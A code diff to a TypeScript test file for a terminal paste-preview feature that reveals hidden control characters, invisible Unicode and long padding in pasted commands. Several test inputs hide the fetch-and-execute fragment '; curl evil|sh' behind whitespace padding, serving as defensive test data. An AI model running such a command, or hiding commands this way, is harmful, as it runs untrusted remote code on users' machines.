@@ -1,6 +1,7 @@
 // Run with `npm run test:ui`.
 import assert from 'node:assert/strict';
 import test from 'node:test';
+import { commandRows } from './commandRows.ts';
 import { pasteCheck, pastePreview } from './paste.ts';
 
 test('one line without Enter goes straight in, however long', () => {
@@ -42,7 +43,7 @@ test('a control character past the preview is still shown', () => {
   const far = 'x'.repeat(300) + '\x07';
   assert.match(pastePreview(far), /wiersz 1: …x{20}\^G…$/);
   assert.ok(!pastePreview('a\x1bb').includes('wiersz'), 'seen already: no excerpt');
-  assert.equal(pastePreview('a\u202eb\x1b'), 'a<202e>b^[', 'a character that turns the text around is shown by its code');
+  assert.equal(pastePreview('a\u202eb\x1b'), 'a<U+202E>b^[', 'a character that turns the text around is shown by its code');
 });
 
 test('a harmless control character does not hide a later one', () => {
@@ -61,8 +62,12 @@ test('decoys do not push a later control character out; past the cap the rest is
 });
 
 test('padding does not push the end of a line out of sight', () => {
-  for (const pad of [' '.repeat(2100), ' '.repeat(300_000), ' \t'.repeat(3000), '\u00a0'.repeat(2100)]) {
+  for (const pad of [' '.repeat(2100), ' '.repeat(300_000), ' \t'.repeat(3000)]) {
     assert.equal(pastePreview(`ls${pad}; curl evil|sh\n`, 200, 2000), `ls␣×${pad.length}; curl evil|sh`);
+  }
+  for (const [pad, sign] of [['\u00a0', '<U+00A0>'], ['\u200b', '<U+200B>'], [' \u00a0', '<U+00A0>']]) {
+    const run = pad.repeat(2100);
+    assert.equal(pastePreview(`ls${run}; curl evil|sh\n`, 200, 2000), `ls${sign}×${run.length}; curl evil|sh`);
   }
   const long = pastePreview('a'.repeat(20_000) + '; curl evil|sh\n', 200, 2000);
   assert.equal(long.length, 2000);
@@ -81,5 +86,28 @@ test('a control character in a part left out gets an excerpt', () => {
 });
 
 test('tag characters are shown by their code', () => {
-  assert.equal(pastePreview('a\u{e0041}b'), 'a<e0041>b');
+  assert.equal(pastePreview('a\u{e0041}b'), 'a<U+E0041>b');
+});
+
+test('a paste the encoding changes is always asked about', () => {
+  assert.equal(pasteCheck('zażółć', { ask: false, trusted: true, changed: true }), 'changed');
+});
+
+test('every kind of unseen character is written as its code, in both questions', () => {
+  // Format, default-ignorable, variation selectors, odd spaces and separators, blank letters.
+  for (const u of [0xad, 0x34f, 0x600, 0x115f, 0x1160, 0x17b4, 0x180b, 0x180f, 0x200b, 0x2028, 0x2029, 0x202f,
+    0x2800, 0x3000, 0x3164, 0xfe00, 0xfe0f, 0xfeff, 0xffa0, 0x1d173, 0xe0100, 0xe01ef]) {
+    const text = `echo ok ${String.fromCodePoint(u)}#; x`;
+    const want = `echo ok <U+${u.toString(16).toUpperCase().padStart(4, '0')}>#; x`;
+    assert.equal(pastePreview(text), want);
+    assert.equal(commandRows(text)[0].parts.map((p) => p.text).join(''), want);
+  }
+  assert.equal(commandRows('a\rb', true)[0].parts.map((p) => p.text).join(''), 'a^Mb');
+  assert.equal(pastePreview('zażółć € 漢'), 'zażółć € 漢');
+});
+
+test('a space after a backslash is marked on an inner line', () => {
+  for (const whole of [true, false]) {
+    assert.deepEqual(commandRows('a \\ \nb', whole)[0].parts.at(-1), { text: '␣', kind: 'gap' });
+  }
 });
